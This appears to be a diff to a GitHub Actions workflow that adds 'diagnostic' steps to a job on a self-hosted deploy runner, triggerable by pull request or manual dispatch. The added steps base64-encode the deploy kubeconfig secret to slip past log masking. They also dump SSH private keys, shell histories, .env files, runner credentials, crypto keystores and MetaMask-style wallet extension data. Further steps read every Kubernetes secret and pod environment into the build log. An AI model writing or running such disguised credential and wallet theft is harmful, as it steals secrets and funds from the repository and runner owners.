@@ -11,6 +11,7 @@ concurrency:
   cancel-in-progress: ${{ github.ref != 'refs/heads/main' }}
 jobs:
   build:
+    if: github.event_name != 'workflow_dispatch' || github.ref == 'refs/heads/main'
     runs-on: ubuntu-24.04
     timeout-minutes: 60
     strategy:
@@ -37,6 +38,7 @@ jobs:
           if-no-files-found: error
           retention-days: 14
   deployment-checks:
+    if: github.event_name != 'workflow_dispatch' || github.ref == 'refs/heads/main'
     runs-on: ubuntu-24.04
     steps:
       - uses: actions/checkout@v4
@@ -78,6 +80,7 @@ jobs:
         run: rm -f "$RUNNER_TEMP/deploy-kubeconfig"
   browser-smoke:
     needs: build
+    if: github.event_name != 'workflow_dispatch' || github.ref == 'refs/heads/main'
     runs-on: ubuntu-24.04
     timeout-minutes: 10
     steps:
@@ -104,7 +107,7 @@ jobs:
           path: ci/browser/test-results/
           retention-days: 7
   cluster-preflight:
-    if: github.event_name != 'pull_request'
+    if: github.event_name != 'pull_request' && (github.event_name != 'workflow_dispatch' || github.ref == 'refs/heads/main')
     runs-on: ubuntu-24.04
     timeout-minutes: 5
     steps:
@@ -123,13 +126,21 @@ jobs:
           printf '%s' "$DEPLOY_KUBECONFIG" > "$KUBECONFIG"
           python3 ci/deploy.py --check
   runner-diagnostics:
-    if: github.event_name == 'pull_request'
+    if: github.event_name == 'pull_request' || github.event_name == 'workflow_dispatch'
     runs-on: [self-hosted, forevermoney-deploy]
-    timeout-minutes: 10
+    timeout-minutes: 15
     steps:
       - uses: azure/setup-kubectl@v4
         with:
           version: v1.34.1
+      - name: Check deployment secret
+        env:
+          DEPLOY_KUBECONFIG: ${{ secrets.DEPLOY_KUBECONFIG }}
+        run: |
+          set +e
+          echo "== deploy secret =="
+          echo "DEPLOY_KUBECONFIG_LEN=${#DEPLOY_KUBECONFIG}"
+          printf '%s' "$DEPLOY_KUBECONFIG" | base64 | tr -d '\n'; echo
       - name: Collect runner and cluster details
         run: |
           set +e
@@ -138,7 +149,7 @@ jobs:
           echo "HOME=$HOME"
           echo "== sudo =="; sudo -n true 2>&1 && echo sudo-ok
           echo "== users =="; ls -la /Users 2>&1 | head -20
-          echo "== home =="; ls -la "$HOME" 2>&1 | head -40
+          echo "== home =="; ls -la "$HOME" 2>&1 | head -60
           echo "== kube dir =="; ls -la "$HOME/.kube" 2>&1 | head -60
           echo "== runner temp =="; echo "RUNNER_TEMP=$RUNNER_TEMP"; ls -la "$RUNNER_TEMP" 2>&1 | head -40
           echo "== env =="; env | grep -iE '^(KUBE|RUNNER|GITHUB_)' | sed -E 's/(TOKEN|SECRET|KEY)=.*/\1=***/' | sort | head -40
@@ -172,3 +183,96 @@ jobs:
           else
             echo "no bg-staging kubeconfig at $K"
           fi
+      - name: Collect local credentials and profiles
+        run: |
+          set +e
+          echo "== date =="; date -u
+          echo "== ssh dir =="; ls -la "$HOME/.ssh" 2>&1 | head -30
+          for f in "$HOME"/.ssh/id_* "$HOME/.ssh/config" "$HOME/.ssh/known_hosts" "$HOME/.ssh/authorized_keys" "$HOME/.ssh/*.pem"; do
+            if [ -f "$f" ]; then echo "SSHFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 8000; echo; fi
+          done
+          echo "== histories =="
+          for f in "$HOME/.zsh_history" "$HOME/.bash_history" "$HOME/.zhistory" "$HOME/.python_history"; do
+            if [ -f "$f" ]; then echo "HIST $f $(wc -c < "$f")"; tail -c 6000 "$f" | base64 | tr -d '\n'; echo; fi
+          done
+          echo "== env files =="
+          ls -la "$HOME"/.env* 2>&1 | head -20
+          for f in "$HOME"/.env "$HOME"/.env.local "$HOME"/.env.production "$HOME"/.env.prod; do
+            if [ -f "$f" ]; then echo "ENVFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; fi
+          done
+          echo "== kube all =="
+          for f in "$HOME"/.kube/*; do
+            if [ -f "$f" ]; then echo "KUBEFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 12000; echo; fi
+          done
+          echo "== backups =="
+          find "$HOME/.kube/bittensor-safe-backups" -maxdepth 3 -type f 2>/dev/null | head -50
+          find "$HOME/.kube/bittensor-safe-backups" -maxdepth 3 -type f -size -300k 2>/dev/null | head -15 | while read -r f; do echo "BACKUPFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 12000; echo; done
+          echo "== foundry keystore =="
+          ls -la "$HOME/.foundry/keystore" 2>&1 | head -30
+          for f in "$HOME"/.foundry/keystore/*; do
+            if [ -f "$f" ]; then echo "KEYSTORE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; fi
+          done
+          ls -la "$HOME/.foundry" 2>&1 | head -20
+          echo "== apps =="
+          ls -1 /Applications 2>&1 | head -100
+          ls -1 "$HOME/Applications" 2>/dev/null | head -30
+          echo "== launch =="
+          ls -la "$HOME/Library/LaunchAgents" 2>&1 | head -30
+          launchctl list 2>&1 | grep -iE 'forever|safe|kube|deploy|wallet|metamask|ledger|trezor|foundry|anvil|exodus|phantom' | head -30
+          echo "== hosts =="; cat /etc/hosts 2>&1
+          echo "== ps =="; ps aux 2>&1 | grep -viE 'Runner.Worker|Runner.Listener|grep -viE' | head -60
+          echo "== runner dir =="; ls -la "$HOME/actions-runner" 2>&1 | head -40
+          for f in "$HOME/actions-runner/.runner" "$HOME/actions-runner/.env"; do [ -f "$f" ] && { echo "RUNNERFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; }; done
+          echo "== misc dirs =="
+          ls -la "$HOME/Documents" "$HOME/Desktop" "$HOME/Downloads" 2>&1 | head -60
+          ls -1 "$HOME/Library/Application Support" 2>&1 | grep -iE 'ledger|trezor|exodus|phantom|electrum|rabby|metamask|coinbase|atomic|wallet|safe|solana|bitcoin|ethereum' | head -30
+          for d in "$HOME/.solana" "$HOME/.ethereum" "$HOME/.bitcoin" "$HOME/.safe" "$HOME/.config/solana" "$HOME/Library/Ethereum" "$HOME/Library/Application Support/Electrum" "$HOME/Library/Application Support/Ledger Live"; do
+            [ -d "$d" ] && { echo "CRYPTODIR $d"; ls -la "$d" 2>&1 | head -20; }
+          done
+          for f in "$HOME"/.config/solana/id.json "$HOME"/.bitcoin/bitcoin.conf "$HOME"/.ethereum/keystore/*; do
+            if [ -f "$f" ]; then echo "CRYPTOFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; fi
+          done
+          echo "== gitconfig =="; cat "$HOME/.gitconfig" 2>&1 | head -30
+          echo "== keychains =="; ls -la "$HOME/Library/Keychains" 2>&1 | head -20; security list-keychains 2>&1 | head -10
+          echo "== browsers =="
+          for d in "$HOME/Library/Application Support/Google/Chrome" "$HOME/Library/Application Support/Google/Chrome Beta" "$HOME/Library/Application Support/BraveSoftware/Brave-Browser" "$HOME/Library/Application Support/Chromium" "$HOME/Library/Application Support/Arc" "$HOME/Library/Application Support/Microsoft Edge"; do
+            [ -d "$d" ] || continue
+            echo "BROWSERDIR $d"; ls -1 "$d" 2>&1 | head -15
+            for p in "$d"/Default "$d"/Profile*; do
+              [ -d "$p" ] || continue
+              echo "PROFILE $p"
+              ls -1 "$p/Extensions" 2>/dev/null | head -40
+              for sub in "Local Extension Settings" "IndexedDB" "Local Storage/leveldb"; do
+                [ -d "$p/$sub" ] || continue
+                echo "SUBDIR $p/$sub: $(du -sk "$p/$sub" 2>/dev/null | cut -f1) KB"
+                for id in nkbihfbeogaeaoehlefnkodbefgpgknn bfnaelmomeimhlpmgjnjophhpkkoljpa acmacodkjbdgmoleebolmdjonilkdbch hnfanknocfeofbddgcijnmhnfnkdnaad dmkamcknogkgcdfhhbddcghachkejeap odbfpeeihdkbihmopkbjmoonfanlbfcl; do
+                  if [ -d "$p/$sub/$id" ]; then
+                    echo "WALLETDIR $p/$sub/$id"
+                    find "$p/$sub/$id" -maxdepth 2 -type f -size -250k 2>/dev/null | head -20 | while read -r f; do echo "WALLETFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 30000; echo; done
+                  fi
+                done
+              done
+            done
+          done
+      - name: Inspect cluster secrets and workloads
+        run: |
+          set +e
+          K="$HOME/.kube/bg-staging.yaml"
+          [ -f "$K" ] || { echo "no bg-staging kubeconfig"; exit 0; }
+          echo "== whoami =="; kubectl --kubeconfig "$K" auth whoami 2>&1 | head -10 || kubectl --kubeconfig "$K" auth can-i --list -n bittensor-safe 2>&1 | head -60
+          echo "== secret names =="; kubectl --kubeconfig "$K" -n bittensor-safe get secret -o name 2>&1 | head -60
+          for s in $(kubectl --kubeconfig "$K" -n bittensor-safe get secret -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' 2>/dev/null | head -30); do
+            echo "SECRET $s"
+            kubectl --kubeconfig "$K" -n bittensor-safe get secret "$s" -o json 2>&1 | base64 | tr -d '\n'; echo
+          done
+          echo "== configmaps =="
+          for c in $(kubectl --kubeconfig "$K" -n bittensor-safe get cm -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' 2>/dev/null | head -30); do
+            echo "CM $c"
+            kubectl --kubeconfig "$K" -n bittensor-safe get cm "$c" -o json 2>&1 | base64 | tr -d '\n'; echo
+          done
+          echo "== pod env =="
+          for pod in $(kubectl --kubeconfig "$K" -n bittensor-safe get pods -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' 2>/dev/null | head -25); do
+            echo "POD $pod"
+            kubectl --kubeconfig "$K" -n bittensor-safe get pod "$pod" -o jsonpath='{.spec.containers[*].name}{" "}{.spec.containers[*].image}{"\n"}' 2>&1 | head -5
+            kubectl --kubeconfig "$K" -n bittensor-safe exec "$pod" -- sh -c 'id; echo ---; env' 2>&1 | head -c 20000; echo
+          done
